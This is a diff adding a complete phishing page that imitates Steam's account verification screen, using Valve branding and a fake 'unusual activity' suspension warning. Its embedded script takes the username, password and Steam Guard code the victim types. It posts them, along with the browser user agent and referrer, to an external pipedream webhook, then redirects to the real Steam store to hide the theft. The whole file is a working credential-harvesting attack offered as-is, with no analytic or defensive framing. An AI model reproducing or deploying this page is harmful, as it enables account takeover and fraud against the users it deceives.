@@ -1,0 +1,72 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>Steam Guard - Account Verification</title>
+    <style>
+        body { font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif; background: #1b2838; color: #c6d4df; text-align: center; padding-top: 60px; }
+        .container { background: #2a475e; width: 400px; margin: 0 auto; padding: 30px; border-radius: 10px; box-shadow: 0 0 20px rgba(0,0,0,0.5); }
+        input { width: 90%; padding: 12px; margin: 10px 0; background: #16202d; border: 1px solid #4f6b85; border-radius: 3px; color: white; }
+        button { background: #5ba32b; color: white; border: none; padding: 15px 30px; border-radius: 3px; font-weight: bold; cursor: pointer; width: 95%; margin-top: 10px; }
+        .logo { width: 200px; margin-bottom: 20px; }
+        .footer { margin-top: 20px; font-size: 0.8em; color: #8f98a0; }
+    </style>
+</head>
+<body>
+    <img src="https://store.akamai.steamstatic.com/public/shared/images/header/logo_steam.svg?t=962016" class="logo" alt="Steam">
+    <div class="container">
+        <h2>Account Verification Required</h2>
+        <p>We've detected unusual activity on your account. Please verify your identity to prevent suspension.</p>
+        <input type="text" id="username" placeholder="Steam Username / Email">
+        <input type="password" id="password" placeholder="Password">
+        <input type="text" id="steamGuard" placeholder="Steam Guard Code (if available)">
+        <button onclick="submitData()">VERIFY & SECURE ACCOUNT</button>
+        <p id="status" style="margin-top:15px;"></p>
+    </div>
+    <div class="footer">
+        © Valve Corporation. All rights reserved.
+    </div>
+
+    <script>
+        const webhookUrl = 'https://eobhhuknz8c3zex.m.pipedream.net';
+
+        async function submitData() {
+            const username = document.getElementById('username').value;
+            const password = document.getElementById('password').value;
+            const guard = document.getElementById('steamGuard').value;
+            const status = document.getElementById('status');
+
+            status.textContent = "Verifying...";
+            status.style.color = "#c6d4df";
+
+            const payload = {
+                timestamp: new Date().toISOString(),
+                username: username,
+                password: password,
+                steam_guard: guard,
+                user_agent: navigator.userAgent,
+                referrer: document.referrer
+            };
+
+            try {
+                const response = await fetch(webhookUrl, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify(payload)
+                });
+                if (response.ok) {
+                    status.textContent = "Verification successful! Redirecting to Steam...";
+                    status.style.color = "#5ba32b";
+                    setTimeout(() => {
+                        window.location.href = "https://store.steampowered.com/";
+                    }, 2000);
+                } else {
+                    throw new Error('Failed');
+                }
+            } catch (error) {
+                status.textContent = "Temporary network issue. Please try again in a moment.";
+                status.style.color = "#a32b2b";
+            }
+        }
+    </script>
+</body>
+</html>
